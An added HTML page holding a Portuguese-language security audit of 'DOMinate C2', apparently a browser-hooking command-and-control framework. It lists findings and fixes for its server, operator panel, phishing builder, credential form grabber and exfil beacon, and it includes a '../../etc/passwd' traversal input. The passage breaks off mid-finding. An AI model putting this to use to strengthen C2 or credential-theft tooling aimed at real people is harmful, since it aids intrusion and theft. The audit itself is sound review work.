@@ -1,0 +1,1526 @@
+<title>DOMinate Audit</title>
+<style>
+  :root {
+    --bg: #F4F3F0;
+    --surface: #FFFFFF;
+    --text: #1A1A1C;
+    --text-muted: #5C5C62;
+    --border: #DEDCD8;
+    --accent: #0E7069;
+    --accent-dim: #E6F3F2;
+    --critical-bg: #FEF2F2;
+    --critical-text: #991B1B;
+    --critical-border: #FECACA;
+    --high-bg: #FFF7ED;
+    --high-text: #9A3412;
+    --high-border: #FED7AA;
+    --medium-bg: #FFFBEB;
+    --medium-text: #854D0E;
+    --medium-border: #FDE68A;
+    --low-bg: #F9FAFB;
+    --low-text: #4B5563;
+    --low-border: #E5E7EB;
+    --code-bg: #F0EFEC;
+    --mono: 'Cascadia Code', 'Fira Code', 'JetBrains Mono', Consolas, 'Courier New', monospace;
+    --sans: -apple-system, 'Segoe UI', system-ui, sans-serif;
+    --stat-critical: #DC2626;
+    --stat-high: #EA580C;
+    --stat-medium: #CA8A04;
+    --stat-low: #9CA3AF;
+  }
+
+  @media (prefers-color-scheme: dark) {
+    :root:not([data-theme="light"]) {
+      --bg: #141518;
+      --surface: #1E2025;
+      --text: #D6D6DA;
+      --text-muted: #8E8E96;
+      --border: #2E3038;
+      --accent: #2DD4BF;
+      --accent-dim: #0F2926;
+      --critical-bg: #2A1215;
+      --critical-text: #FCA5A5;
+      --critical-border: #7F1D1D;
+      --high-bg: #2A1A0E;
+      --high-text: #FDBA74;
+      --high-border: #7C2D12;
+      --medium-bg: #2A2410;
+      --medium-text: #FDE68A;
+      --medium-border: #713F12;
+      --low-bg: #1A1B1F;
+      --low-text: #9CA3AF;
+      --low-border: #374151;
+      --code-bg: #25272D;
+      --stat-critical: #EF4444;
+      --stat-high: #F97316;
+      --stat-medium: #EAB308;
+      --stat-low: #6B7280;
+    }
+  }
+  :root[data-theme="dark"] {
+    --bg: #141518;
+    --surface: #1E2025;
+    --text: #D6D6DA;
+    --text-muted: #8E8E96;
+    --border: #2E3038;
+    --accent: #2DD4BF;
+    --accent-dim: #0F2926;
+    --critical-bg: #2A1215;
+    --critical-text: #FCA5A5;
+    --critical-border: #7F1D1D;
+    --high-bg: #2A1A0E;
+    --high-text: #FDBA74;
+    --high-border: #7C2D12;
+    --medium-bg: #2A2410;
+    --medium-text: #FDE68A;
+    --medium-border: #713F12;
+    --low-bg: #1A1B1F;
+    --low-text: #9CA3AF;
+    --low-border: #374151;
+    --code-bg: #25272D;
+    --stat-critical: #EF4444;
+    --stat-high: #F97316;
+    --stat-medium: #EAB308;
+    --stat-low: #6B7280;
+  }
+
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: var(--sans);
+    font-size: 15px;
+    line-height: 1.6;
+    -webkit-font-smoothing: antialiased;
+  }
+
+  .container {
+    max-width: 960px;
+    margin: 0 auto;
+    padding: 2rem 1.5rem 4rem;
+  }
+
+  /* Header */
+  .header {
+    border-bottom: 2px solid var(--accent);
+    padding-bottom: 1.5rem;
+    margin-bottom: 2rem;
+  }
+  .header-top {
+    display: flex;
+    align-items: baseline;
+    gap: 1rem;
+    flex-wrap: wrap;
+  }
+  .header h1 {
+    font-family: var(--mono);
+    font-size: 1.5rem;
+    font-weight: 700;
+    letter-spacing: -0.02em;
+    color: var(--accent);
+    text-wrap: balance;
+  }
+  .header-meta {
+    font-size: 0.8rem;
+    color: var(--text-muted);
+    font-family: var(--mono);
+  }
+  .header p {
+    margin-top: 0.5rem;
+    color: var(--text-muted);
+    font-size: 0.9rem;
+    max-width: 65ch;
+  }
+
+  /* Stats bar */
+  .stats {
+    display: grid;
+    grid-template-columns: repeat(5, 1fr);
+    gap: 1px;
+    background: var(--border);
+    border-radius: 6px;
+    overflow: hidden;
+    margin-bottom: 2rem;
+  }
+  .stat {
+    background: var(--surface);
+    padding: 1rem;
+    text-align: center;
+  }
+  .stat-value {
+    font-family: var(--mono);
+    font-size: 1.75rem;
+    font-weight: 700;
+    font-variant-numeric: tabular-nums;
+    line-height: 1;
+  }
+  .stat-label {
+    font-size: 0.7rem;
+    text-transform: uppercase;
+    letter-spacing: 0.08em;
+    margin-top: 0.35rem;
+    font-weight: 600;
+  }
+  .stat--critical .stat-value { color: var(--stat-critical); }
+  .stat--critical .stat-label { color: var(--stat-critical); }
+  .stat--high .stat-value { color: var(--stat-high); }
+  .stat--high .stat-label { color: var(--stat-high); }
+  .stat--medium .stat-value { color: var(--stat-medium); }
+  .stat--medium .stat-label { color: var(--stat-medium); }
+  .stat--low .stat-value { color: var(--stat-low); }
+  .stat--low .stat-label { color: var(--stat-low); }
+  .stat--total .stat-value { color: var(--text); }
+  .stat--total .stat-label { color: var(--text-muted); }
+
+  /* Severity bar visualization */
+  .severity-bar {
+    display: flex;
+    height: 6px;
+    border-radius: 3px;
+    overflow: hidden;
+    margin-bottom: 2rem;
+  }
+  .severity-bar span {
+    transition: width 0.3s ease;
+  }
+
+  /* Section */
+  .section {
+    margin-bottom: 2.5rem;
+  }
+  .section-header {
+    display: flex;
+    align-items: center;
+    gap: 0.75rem;
+    padding: 0.75rem 0;
+    border-bottom: 1px solid var(--border);
+    margin-bottom: 1rem;
+    cursor: pointer;
+    user-select: none;
+  }
+  .section-header:hover {
+    color: var(--accent);
+  }
+  .section-header h2 {
+    font-family: var(--mono);
+    font-size: 1rem;
+    font-weight: 600;
+    flex: 1;
+  }
+  .section-count {
+    font-family: var(--mono);
+    font-size: 0.8rem;
+    color: var(--text-muted);
+  }
+  .section-toggle {
+    font-size: 0.75rem;
+    color: var(--text-muted);
+    transition: transform 0.2s;
+  }
+  .section.collapsed .section-toggle {
+    transform: rotate(-90deg);
+  }
+  .section.collapsed .section-body {
+    display: none;
+  }
+
+  /* Finding */
+  .finding {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    margin-bottom: 0.5rem;
+    overflow: hidden;
+  }
+  .finding-header {
+    display: flex;
+    align-items: flex-start;
+    gap: 0.75rem;
+    padding: 0.75rem 1rem;
+    cursor: pointer;
+    user-select: none;
+  }
+  .finding-header:hover {
+    background: var(--accent-dim);
+  }
+  .finding.expanded .finding-detail {
+    display: block;
+  }
+  .finding-detail {
+    display: none;
+    padding: 0 1rem 1rem;
+    border-top: 1px solid var(--border);
+  }
+
+  /* Badge */
+  .badge {
+    display: inline-block;
+    font-family: var(--mono);
+    font-size: 0.65rem;
+    font-weight: 700;
+    text-transform: uppercase;
+    letter-spacing: 0.06em;
+    padding: 0.15em 0.5em;
+    border-radius: 3px;
+    white-space: nowrap;
+    flex-shrink: 0;
+    margin-top: 0.15rem;
+  }
+  .badge--critical {
+    background: var(--critical-bg);
+    color: var(--critical-text);
+    border: 1px solid var(--critical-border);
+  }
+  .badge--high {
+    background: var(--high-bg);
+    color: var(--high-text);
+    border: 1px solid var(--high-border);
+  }
+  .badge--medium {
+    background: var(--medium-bg);
+    color: var(--medium-text);
+    border: 1px solid var(--medium-border);
+  }
+  .badge--low {
+    background: var(--low-bg);
+    color: var(--low-text);
+    border: 1px solid var(--low-border);
+  }
+
+  .finding-title {
+    font-weight: 600;
+    font-size: 0.9rem;
+    flex: 1;
+    line-height: 1.4;
+  }
+  .finding-file {
+    font-family: var(--mono);
+    font-size: 0.75rem;
+    color: var(--text-muted);
+    flex-shrink: 0;
+    text-align: right;
+    margin-top: 0.15rem;
+  }
+
+  .finding-detail h4 {
+    font-size: 0.75rem;
+    text-transform: uppercase;
+    letter-spacing: 0.06em;
+    color: var(--text-muted);
+    margin: 0.75rem 0 0.25rem;
+    font-weight: 600;
+  }
+  .finding-detail p {
+    font-size: 0.85rem;
+    line-height: 1.55;
+    max-width: 70ch;
+  }
+  .finding-detail code {
+    font-family: var(--mono);
+    font-size: 0.8rem;
+    background: var(--code-bg);
+    padding: 0.1em 0.35em;
+    border-radius: 2px;
+  }
+
+  /* Action items */
+  .actions {
+    background: var(--accent-dim);
+    border: 1px solid var(--accent);
+    border-radius: 6px;
+    padding: 1.25rem 1.5rem;
+    margin-top: 2rem;
+  }
+  .actions h2 {
+    font-family: var(--mono);
+    font-size: 1rem;
+    color: var(--accent);
+    margin-bottom: 1rem;
+  }
+  .actions ol {
+    padding-left: 1.25rem;
+  }
+  .actions li {
+    font-size: 0.88rem;
+    margin-bottom: 0.6rem;
+    line-height: 1.5;
+  }
+  .actions li strong {
+    font-weight: 700;
+  }
+
+  /* Subsystem tag */
+  .subsys-tag {
+    display: inline-block;
+    font-family: var(--mono);
+    font-size: 0.65rem;
+    color: var(--text-muted);
+    border: 1px solid var(--border);
+    padding: 0.1em 0.4em;
+    border-radius: 2px;
+    margin-left: 0.5rem;
+    vertical-align: middle;
+  }
+
+  /* Note callout */
+  .note {
+    background: var(--medium-bg);
+    border-left: 3px solid var(--stat-medium);
+    padding: 0.75rem 1rem;
+    font-size: 0.85rem;
+    color: var(--medium-text);
+    margin: 1rem 0;
+    border-radius: 0 4px 4px 0;
+  }
+
+  /* Responsive */
+  @media (max-width: 640px) {
+    .stats { grid-template-columns: repeat(3, 1fr); }
+    .finding-header { flex-wrap: wrap; }
+    .finding-file { width: 100%; text-align: left; margin-top: 0.25rem; }
+    .container { padding: 1rem; }
+  }
+</style>
+
+<div class="container">
+
+  <div class="header">
+    <div class="header-top">
+      <h1>DOMinate C2 &mdash; Auditoria de C&oacute;digo</h1>
+      <span class="header-meta">2026-08-13</span>
+    </div>
+    <p>Auditoria completa de seguran&ccedil;a do framework. 144 arquivos fonte auditados em 5 subsistemas: Server, Panel, Hook Engine, Hooklet+Delivery, M&oacute;dulos JS.</p>
+  </div>
+
+  <div class="stats">
+    <div class="stat stat--critical">
+      <div class="stat-value">11</div>
+      <div class="stat-label">Critical</div>
+    </div>
+    <div class="stat stat--high">
+      <div class="stat-value">29</div>
+      <div class="stat-label">High</div>
+    </div>
+    <div class="stat stat--medium">
+      <div class="stat-value">66</div>
+      <div class="stat-label">Medium</div>
+    </div>
+    <div class="stat stat--low">
+      <div class="stat-value">50</div>
+      <div class="stat-label">Low</div>
+    </div>
+    <div class="stat stat--total">
+      <div class="stat-value">156</div>
+      <div class="stat-label">Total</div>
+    </div>
+  </div>
+
+  <div class="severity-bar">
+    <span style="width:7.1%;background:var(--stat-critical)"></span>
+    <span style="width:18.6%;background:var(--stat-high)"></span>
+    <span style="width:42.3%;background:var(--stat-medium)"></span>
+    <span style="width:32.1%;background:var(--stat-low)"></span>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- SECTION 1: SERVER CORE + API -->
+  <!-- ============================================================ -->
+  <div class="section" id="server">
+    <div class="section-header" onclick="toggleSection(this)">
+      <span class="section-toggle">&#9660;</span>
+      <h2>server/ &mdash; Core + API</h2>
+      <span class="section-count">30 findings &middot; 4C 7H 8M 11L</span>
+    </div>
+    <div class="section-body">
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--critical">Critical</span>
+          <span class="finding-title">Path traversal na leitura de m&oacute;dulos JS</span>
+          <span class="finding-file">server/api/modules.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>A rota que carrega m&oacute;dulos JS aceita paths do usu&aacute;rio sem sanitiza&ccedil;&atilde;o. Um atacante autenticado pode usar <code>../../etc/passwd</code> para ler arquivos arbitr&aacute;rios do servidor.</p>
+          <h4>Fix</h4>
+          <p>Resolver o path e validar que est&aacute; dentro do diret&oacute;rio <code>modules/</code> usando <code>Path.resolve().is_relative_to(MODULES_DIR)</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--critical">Critical</span>
+          <span class="finding-title">YAML path traversal no hooklet engine</span>
+          <span class="finding-file">server/api/hooklets.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>A rota que carrega hooklets YAML aceita paths que podem traversar para fora do diret&oacute;rio <code>hooklets/</code>. Mesma classe de vuln do path traversal acima, aplicada ao carregamento de YAMLs.</p>
+          <h4>Fix</h4>
+          <p>Canonicalizar o path e verificar prefixo. Usar <code>safe_load</code> do YAML (j&aacute; usado) e restringir o path com <code>is_relative_to()</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--critical">Critical</span>
+          <span class="finding-title">Session hijacking via resump&ccedil;&atilde;o n&atilde;o autenticada</span>
+          <span class="finding-file">server/core/session_manager.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>O mecanismo de resump&ccedil;&atilde;o de sess&atilde;o (quando o hook reconecta) n&atilde;o exige prova de identidade al&eacute;m do <code>session_id</code>. Um atacante que capture o session_id pode resumir a sess&atilde;o de outro hook.</p>
+          <h4>Fix</h4>
+          <p>Adicionar um <code>resume_token</code> criptogr&aacute;fico (HMAC do session_id + session_key) que o hook deve apresentar para reconexões. Rejeitar resump&ccedil;&otilde;es sem token v&aacute;lido.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--critical">Critical</span>
+          <span class="finding-title">Auth middleware bypass via prefix-matching</span>
+          <span class="finding-file">server/main.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>A lista <code>_PUBLIC_PATHS</code> usa <code>startswith()</code> para determinar rotas p&uacute;blicas. Se um path p&uacute;blico &eacute; <code>/api/v1/hook</code>, ent&atilde;o <code>/api/v1/hooklets</code> tamb&eacute;m passa pelo bypass. Qualquer rota cujo prefix case com um path p&uacute;blico &eacute; acess&iacute;vel sem JWT.</p>
+          <h4>Fix</h4>
+          <p>Usar match exato ou garantir que paths p&uacute;blicos terminam com <code>/</code>. Alternativamente, usar um set de rotas exatas e checar com <code>path in _PUBLIC_PATHS</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">Session key exposta na resposta da API</span>
+          <span class="finding-file">server/api/sessions.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>A rota de listagem/detalhe de sess&otilde;es retorna a <code>session_key</code> (chave AES) no JSON de resposta. Um operador com acesso ao painel pode extrair a chave e decriptar o tr&aacute;fego C2 de qualquer sess&atilde;o.</p>
+          <h4>Fix</h4>
+          <p>Nunca incluir <code>session_key</code> em respostas da API. Filtrar campos sens&iacute;veis na serializa&ccedil;&atilde;o.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">CORS wildcard permite qualquer origem</span>
+          <span class="finding-file">server/main.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>O middleware CORS est&aacute; configurado com <code>allow_origins=["*"]</code>, permitindo que qualquer site fa&ccedil;a requests autenticados &agrave; API do C2.</p>
+          <h4>Fix</h4>
+          <p>Restringir para origens espec&iacute;ficas (painel, hook endpoints). Em ambiente local, usar <code>localhost:8443</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">SECRET_KEY regenerada a cada restart</span>
+          <span class="finding-file">server/config.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>A chave JWT (<code>SECRET_KEY</code>) &eacute; gerada com <code>secrets.token_hex()</code> no import, sem persist&ecirc;ncia. Todo restart do servidor invalida todos os JWTs e sess&otilde;es do painel.</p>
+          <h4>Fix</h4>
+          <p>Persistir a SECRET_KEY em arquivo ou env var (<code>DOM_SECRET_KEY</code>). Gerar automaticamente apenas na primeira execu&ccedil;&atilde;o.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">SSRF no auto-generate de hooklets</span>
+          <span class="finding-file">server/api/builders.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>O endpoint de auto-generate aceita URL do usu&aacute;rio e faz fetch server-side sem valida&ccedil;&atilde;o, permitindo SSRF contra servi&ccedil;os internos.</p>
+          <h4>Fix</h4>
+          <p>Validar URL contra allowlist. Bloquear IPs privados (10.x, 172.16-31.x, 192.168.x, 127.x, ::1). Usar timeout curto.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">Sem rate limiting no login</span>
+          <span class="finding-file">server/api/auth.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>O endpoint de login n&atilde;o tem rate limiting. Brute-force de credenciais &eacute; trivial.</p>
+          <h4>Fix</h4>
+          <p>Implementar rate limit por IP (ex: 5 tentativas/minuto). Ap&oacute;s X falhas, adicionar delay progressivo.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">Config response vaza session key</span>
+          <span class="finding-file">server/api/sessions.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Endpoint de configura&ccedil;&atilde;o retorna dados que incluem a session key sem encripta&ccedil;&atilde;o.</p>
+          <h4>Fix</h4>
+          <p>Remover session_key de todas as respostas de API. Se necess&aacute;rio para debug, proteger com flag expl&iacute;cito.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">Broadcast envia mensagens n&atilde;o encriptadas aos hooks</span>
+          <span class="finding-file">server/core/ws_handler.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Mensagens de broadcast s&atilde;o enviadas em plaintext para todas as sess&otilde;es, ignorando a encripta&ccedil;&atilde;o AES-GCM individual de cada sess&atilde;o.</p>
+          <h4>Fix</h4>
+          <p>Encriptar cada mensagem de broadcast com a session_key individual de cada hook antes de enviar.</p>
+        </div>
+      </div>
+
+      <div class="note">
+        8 findings MEDIUM e 11 LOW neste subsistema. Detalhes dispon&iacute;veis sob solicita&ccedil;&atilde;o ao Auditor.
+      </div>
+
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- SECTION 2: PANEL REACT -->
+  <!-- ============================================================ -->
+  <div class="section" id="panel">
+    <div class="section-header" onclick="toggleSection(this)">
+      <span class="section-toggle">&#9660;</span>
+      <h2>panel/ &mdash; React Operator Panel</h2>
+      <span class="section-count">25 findings &middot; 2C 5H 10M 8L</span>
+    </div>
+    <div class="section-body">
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--critical">Critical</span>
+          <span class="finding-title">JWT token no query param da URL WebSocket</span>
+          <span class="finding-file">panel/src/ws/realtime.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>O token JWT &eacute; enviado como query parameter na URL do WebSocket (<code>ws://host/ws?token=JWT</code>). URLs com tokens aparecem em logs de proxy, browser history, e headers Referer.</p>
+          <h4>Fix</h4>
+          <p>Enviar o JWT no primeiro message ap&oacute;s conectar ao WS, n&atilde;o na URL. O server deve autenticar ap&oacute;s receber o primeiro frame.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--critical">Critical</span>
+          <span class="finding-title">Sem valida&ccedil;&atilde;o de mensagens WS + reconnect a cada navega&ccedil;&atilde;o</span>
+          <span class="finding-file">panel/src/ws/realtime.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Mensagens recebidas via WebSocket s&atilde;o processadas sem valida&ccedil;&atilde;o de schema ou tipo. Combinado com o reconnect autom&aacute;tico a cada navega&ccedil;&atilde;o do painel, cria janelas para inje&ccedil;&atilde;o de mensagens maliciosas.</p>
+          <h4>Fix</h4>
+          <p>Validar schema de cada mensagem WS antes de processar. Manter a conex&atilde;o WS persistente entre navega&ccedil;&otilde;es (singleton global ou context provider).</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">JWT armazenado em localStorage</span>
+          <span class="finding-file">panel/src/api.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>O token JWT &eacute; salvo em <code>localStorage</code>, acess&iacute;vel via XSS. Em um framework C2 que lida com XSS, isso &eacute; iron&iacute;a e risco real.</p>
+          <h4>Fix</h4>
+          <p>Usar cookie httpOnly + SameSite=Strict. Se localStorage for necess&aacute;rio, encriptar o token com uma chave derivada da sess&atilde;o.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">Raw fetch bypassa auth centralizado</span>
+          <span class="finding-file">panel/src/views/</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Alguns componentes usam <code>fetch()</code> direto em vez do wrapper de API centralizado, pulando headers de autentica&ccedil;&atilde;o e error handling.</p>
+          <h4>Fix</h4>
+          <p>Substituir todos os <code>fetch()</code> diretos pelo wrapper <code>api.js</code>. Lint rule para prevenir.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">WS desconecta a cada navega&ccedil;&atilde;o do SPA</span>
+          <span class="finding-file">panel/src/ws/realtime.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>O WebSocket &eacute; criado/destru&iacute;do a cada mudan&ccedil;a de rota no React. Isso causa perda de eventos durante transi&ccedil;&otilde;es e overhead de reconex&atilde;o.</p>
+          <h4>Fix</h4>
+          <p>Mover o WS para um singleton fora do ciclo de vida dos componentes (React context no App root).</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">Fetch de c2-url sem autentica&ccedil;&atilde;o</span>
+          <span class="finding-file">panel/src/api.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>O painel faz um fetch para obter a URL do C2 sem incluir token JWT, expondo a configura&ccedil;&atilde;o do C2 a qualquer request n&atilde;o autenticado.</p>
+          <h4>Fix</h4>
+          <p>Incluir JWT no fetch de configura&ccedil;&atilde;o. Verificar que a rota &eacute; protegida server-side.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">JSON parse silencioso em falha</span>
+          <span class="finding-file">panel/src/api.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Falhas de <code>response.json()</code> s&atilde;o silenciadas com catch vazio, escondendo erros da API e corrompendo estado do frontend.</p>
+          <h4>Fix</h4>
+          <p>Tratar erros de parse exibindo notifica&ccedil;&atilde;o ao operador. Logar o response body para debug.</p>
+        </div>
+      </div>
+
+      <div class="note">
+        10 findings MEDIUM e 8 LOW neste subsistema. Detalhes dispon&iacute;veis sob solicita&ccedil;&atilde;o ao Auditor.
+      </div>
+
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- SECTION 3: HOOKLET ENGINE + DELIVERY -->
+  <!-- ============================================================ -->
+  <div class="section" id="hooklet">
+    <div class="section-header" onclick="toggleSection(this)">
+      <span class="section-toggle">&#9660;</span>
+      <h2>hooklet_engine/ + delivery/ &mdash; Builders</h2>
+      <span class="section-count">32 findings &middot; 1C 5H 16M 10L</span>
+    </div>
+    <div class="section-body">
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--critical">Critical</span>
+          <span class="finding-title">Path traversal em _read_module()</span>
+          <span class="finding-file">hooklet_engine/builder.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>A fun&ccedil;&atilde;o <code>_read_module()</code> aceita nomes de m&oacute;dulo sem validar que o path resultante est&aacute; dentro do diret&oacute;rio de m&oacute;dulos. <code>../../etc/passwd</code> como nome de m&oacute;dulo l&ecirc; arquivos arbitr&aacute;rios.</p>
+          <h4>Fix</h4>
+          <p>Canonicalizar o path com <code>Path.resolve()</code> e validar com <code>is_relative_to()</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">c2_url JS injection no builder</span>
+          <span class="finding-file">hooklet_engine/builder.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>A <code>c2_url</code> &eacute; interpolada diretamente em c&oacute;digo JavaScript gerado sem sanitiza&ccedil;&atilde;o. Um valor malicioso pode injetar c&oacute;digo JS no bundle.</p>
+          <h4>Fix</h4>
+          <p>Usar <code>json.dumps()</code> para escapar a string antes de interpolar em JS.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">_morph_variables corrompe por substring match</span>
+          <span class="finding-file">hooklet_engine/builder.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>O morphing de vari&aacute;veis usa replace sem word boundaries. Renomear <code>_key</code> tamb&eacute;m afeta <code>_keyPair</code>, <code>sessionKey</code>, etc.</p>
+          <h4>Fix</h4>
+          <p>Usar regex com <code>\b</code> (word boundaries) ou AST-based renaming.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">Inje&ccedil;&atilde;o de URL em phishing builder</span>
+          <span class="finding-file">delivery/builders/phishing.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>URLs fornecidas pelo operador s&atilde;o inseridas em HTML/JS sem escaping, permitindo XSS no pr&oacute;prio delivery.</p>
+          <h4>Fix</h4>
+          <p>Sanitizar todas as URLs com HTML entity encoding antes de inserir em atributos.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">Set-Cookie perdido no proxy</span>
+          <span class="finding-file">hooklet_engine/proxy/reverse_proxy.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>O reverse proxy n&atilde;o propaga headers <code>Set-Cookie</code> da resposta upstream, quebrando autentica&ccedil;&atilde;o de apps proxied.</p>
+          <h4>Fix</h4>
+          <p>Incluir <code>Set-Cookie</code> na lista de headers propagados.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">response_injector HTML injection</span>
+          <span class="finding-file">hooklet_engine/proxy/reverse_proxy.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>O injector de response insere conte&uacute;do HTML sem sanitizar, potencialmente corrompendo a p&aacute;gina proxied.</p>
+          <h4>Fix</h4>
+          <p>Validar que a inje&ccedil;&atilde;o ocorre em ponto seguro (antes do <code>&lt;/body&gt;</code>) e n&atilde;o quebra tags abertas.</p>
+        </div>
+      </div>
+
+      <div class="note">
+        16 findings MEDIUM e 10 LOW neste subsistema. Detalhes dispon&iacute;veis sob solicita&ccedil;&atilde;o ao Auditor.
+      </div>
+
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- SECTION 4: JS MODULES -->
+  <!-- ============================================================ -->
+  <div class="section" id="modules">
+    <div class="section-header" onclick="toggleSection(this)">
+      <span class="section-toggle">&#9660;</span>
+      <h2>modules/ &mdash; Browser Modules (41 arquivos)</h2>
+      <span class="section-count">31 findings &middot; 1C 5H 15M 10L</span>
+    </div>
+    <div class="section-body">
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--critical">Critical</span>
+          <span class="finding-title">Conflito de prototype hooks entre form_grabber e request_intercept</span>
+          <span class="finding-file">modules/creds/form_grabber.js, modules/network/</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Ambos os m&oacute;dulos sobrescrevem <code>XMLHttpRequest.prototype.open/send</code> e <code>fetch</code>. Quando rodando simultaneamente, um sobrescreve o hook do outro, perdendo dados ou causando loops infinitos.</p>
+          <h4>Fix</h4>
+          <p>Implementar um sistema centralizado de hooks (proxy pattern) que permite m&uacute;ltiplos interceptors encadeados sem conflito.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">Beacon cria listeners &oacute;rf&atilde;os</span>
+          <span class="finding-file">modules/exfil/beacon.js</span>
